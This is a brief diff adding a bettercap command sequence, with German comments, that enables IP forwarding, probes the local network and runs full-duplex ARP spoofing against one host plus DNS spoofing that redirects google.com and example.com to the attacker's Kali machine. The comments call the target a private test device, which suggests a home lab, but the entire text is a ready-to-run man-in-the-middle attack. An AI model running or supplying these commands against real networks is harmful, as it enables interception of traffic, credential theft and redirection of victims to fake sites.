@@ -1,0 +1,10 @@
+sudo sysctl -w net.ipv4.ip_forward=1
+sudo bettercap -iface eth0
+net.probe on
+net.show
+set arp.spoof.targets 192.168.1.15  # IP des privaten Testgeräts
+set arp.spoof.fullduplex true        # Täuscht sowohl Ziel als auch Router
+set dns.spoof.domains google.com, example.com
+set dns.spoof.address 192.168.1.10   # Deine eigene Kali-IP (wo z.B. ein Webserver läuft)
+arp.spoof on
+dns.spoof on
